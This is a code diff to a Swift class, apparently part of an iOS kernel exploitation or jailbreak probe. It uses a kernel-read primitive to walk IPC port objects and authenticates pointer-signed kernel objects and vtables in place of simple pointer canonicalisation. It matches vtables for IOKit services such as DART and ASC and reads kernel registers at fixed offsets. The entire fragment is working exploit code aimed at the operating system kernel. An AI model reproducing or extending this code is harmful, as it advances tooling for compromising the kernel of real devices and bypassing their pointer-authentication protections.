@@ -1359,12 +1359,13 @@ final class AGXUATProbe {
             let port = task_get_ipc_port_object(task, svc)
             emit(String(format: "CONF2: %@ port=0x%llx", label, port))
             guard plausibleKernelVA(port) else { emit("CONF2: \(label) bad port"); return }
-            guard let kraw = safeKread(port &+ 0x50) else { return }
-            let kobj = canonicalize(kraw)
-            emit(String(format: "CONF2: %@ kraw=0x%llx kobj=0x%llx", label, kraw, kobj))
-            guard plausibleKernelVA(kobj) else { emit("CONF2: \(label) bad kobj"); return }
+            let kobj = ds_auth_kobject(port)
+            emit(String(format: "CONF2: %@ kobj=0x%llx", label, kobj))
+            guard ds_isvalid(kobj) && plausibleKernelVA(kobj) else {
+                emit("CONF2: \(label) bad kobj"); return
+            }
             guard let rawvp = safeKread(kobj) else { return }
-            let vp = canonicalize(rawvp)
+            let vp = ds_auth_vtable(kobj, rawvp)
             emit(String(format: "CONF2: %@ rawvp=0x%llx vp=0x%llx exp=0x%llx %@",
                         label, rawvp, vp, expected, vp == expected ? "MATCH" : "MISMATCH"))
             guard vp == expected else { return }
@@ -1412,11 +1413,13 @@ final class AGXUATProbe {
                     let path = pathOf(svc)
                     if path.contains("dart-sio") {
                         let port = task_get_ipc_port_object(task, svc)
-                        emit(String(format: "CONF2: DART port=0x%llx path=%@", port, path))
-                        if plausibleKernelVA(port), let kraw = safeKread(port &+ 0x50) {
-                            let kobj = canonicalize(kraw)
-                            if plausibleKernelVA(kobj), let rawvp = safeKread(kobj) {
-                                let vp = canonicalize(rawvp)
+                        emit(String(format: "CONF2: DART svc=0x%x port=0x%llx path=%@", svc, port, path))
+                        if plausibleKernelVA(port) {
+                            let kobj = ds_auth_kobject(port)
+                            emit(String(format: "CONF2: DART kobj=0x%llx", kobj))
+                            if ds_isvalid(kobj) && plausibleKernelVA(kobj),
+                               let rawvp = safeKread(kobj) {
+                                let vp = ds_auth_vtable(kobj, rawvp)
                                 emit(String(format: "CONF2: DART rawvp=0x%llx vp=0x%llx exp=0x%llx %@",
                                             rawvp, vp, expDart, vp == expDart ? "MATCH" : "MISMATCH"))
                                 if vp == expDart {
@@ -1449,12 +1452,14 @@ final class AGXUATProbe {
             if entry != 0 {
                 inspectPort(entry, label: "ASC", expected: expAsc, dumpIvars: false)
                 let port = task_get_ipc_port_object(task, entry)
-                if plausibleKernelVA(port), let kraw = safeKread(port &+ 0x50) {
-                    let kobj = canonicalize(kraw)
-                    if plausibleKernelVA(kobj), let rawvp = safeKread(kobj) {
-                        let vp = canonicalize(rawvp)
+                if plausibleKernelVA(port) {
+                    let kobj = ds_auth_kobject(port)
+                    emit(String(format: "CONF2: ASC kobj=0x%llx", kobj))
+                    if ds_isvalid(kobj) && plausibleKernelVA(kobj),
+                       let rawvp = safeKread(kobj) {
+                        let vp = ds_auth_vtable(kobj, rawvp)
                         if vp == expAsc, let regsRaw = safeKread(kobj &+ 0x100) {
-                            let regs = canonicalize(regsRaw)
+                            let regs = regsRaw
                             emit(String(format: "CONF2: ASC regs(+0x100)=0x%llx", regs))
                             if regs >= 0xffff_fff0_0000_0000 {
                                 // Read the unaligned signature via aligned qwords.
